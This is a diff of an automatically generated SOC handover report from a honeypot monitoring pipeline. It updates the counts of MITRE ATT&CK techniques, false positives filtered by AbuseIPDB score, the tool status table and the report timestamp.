@@ -1201,27 +437,17 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 | TTP ID | Count |
 |---|---|
-| [T1592](https://attack.mitre.org/techniques/T1592) | 60 |
-| [T1078](https://attack.mitre.org/techniques/T1078) | 50 |
-| [T1083](https://attack.mitre.org/techniques/T1083) | 2 |
-| [T1110.001](https://attack.mitre.org/techniques/T1110/001) | 2 |
-| [T1059.004](https://attack.mitre.org/techniques/T1059/004) | 1 |
+| [T1592](https://attack.mitre.org/techniques/T1592) | 7 |
+| [T1078](https://attack.mitre.org/techniques/T1078) | 5 |
 
 ---
 
-## 🔕 False Positive Summary (24 filtered)
+## 🔕 False Positive Summary (6 filtered)
 
 | Reason | Count |
 |---|---|
-| AbuseIPDB score 0 below threshold 25 | 10 |
-| AbuseIPDB score 15 below threshold 25 | 1 |
-| AbuseIPDB score 19 below threshold 25 | 2 |
-| AbuseIPDB score 2 below threshold 25 | 1 |
-| AbuseIPDB score 22 below threshold 25 | 1 |
-| AbuseIPDB score 23 below threshold 25 | 1 |
-| AbuseIPDB score 24 below threshold 25 | 2 |
-| AbuseIPDB score 4 below threshold 25 | 1 |
-| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 5 |
+| AbuseIPDB score 0 below threshold 25 | 4 |
+| Mass-scanner pattern: no commands, no downloads, ≤2 login attempts | 2 |
 
 > FP threshold: AbuseIPDB score < 25. Known scanner ISPs auto-filtered.
 
@@ -1232,19 +458,19 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 | Tool | Role | Status |
 |---|---|---|
 | Tool 05  | Network Monitor (port 2222) | ✅ HEALTHY |
-| Tool 26  | Incident Timeline Generator | ✅ 127 cases |
-| Tool 34  | Credential Extractor        | ✅ 166 attempts |
-| Tool 35  | SSH Fingerprint Aggregator  | ✅ 18 fingerprints |
-| Tool 36  | Command Clustering          | ✅ 11 clusters |
-| Tool 27  | Threat Intel Feeder         | ✅ 86 IPs enriched |
-| Tool 29  | False Positive Tracker      | ✅ 24 filtered (18.9%) |
+| Tool 26  | Incident Timeline Generator | ✅ 13 cases |
+| Tool 34  | Credential Extractor        | ✅ 140 attempts |
+| Tool 35  | SSH Fingerprint Aggregator  | ✅ 4 fingerprints |
+| Tool 36  | Command Clustering          | ✅ 2 clusters |
+| Tool 27  | Threat Intel Feeder         | ✅ 12 IPs enriched |
+| Tool 29  | False Positive Tracker      | ✅ 6 filtered (46.2%) |
 | Tool 30  | Metric Exporter             | ✅ stats.json written |
-| Tool 30b | ASN Clustering              | ✅ 36 ASNs |
+| Tool 30b | ASN Clustering              | ✅ 10 ASNs |
 | Tool 31  | Malware Analyzer            | ✅ 49 files |
 | Tool 33  | YARA Classifier             | ✅ 39 classified |
 | Tool 28  | SOC Handover Report         | ✅ This report (v2.2) |
 
-> **Report grouping:** 44 priority case(s) shown individually · 55 recon entry/entries in table (4 group(s) consolidating 8 session(s)).
+> **Report grouping:** 4 priority case(s) shown individually · 3 recon entry/entries in table (0 group(s) consolidating 0 session(s)).
 
 ---
 
@@ -1279,4 +505,4 @@ _`1d64be0ba1bd9924c3e29ae460db9407e4e33afeb864c9e39377ae4a87fa09db` (1d64be0ba1b
 
 _Generated by THIR · Tool 28 v2.3 · SOC Handover Report Generator_  
 _Pipeline: `Aegispub/thir-ha · Oracle Cloud HA_  
-_Report time: 2026-12-09T08:28:16Z_
+_Report time: 2026-12-10T01:55:08Z_
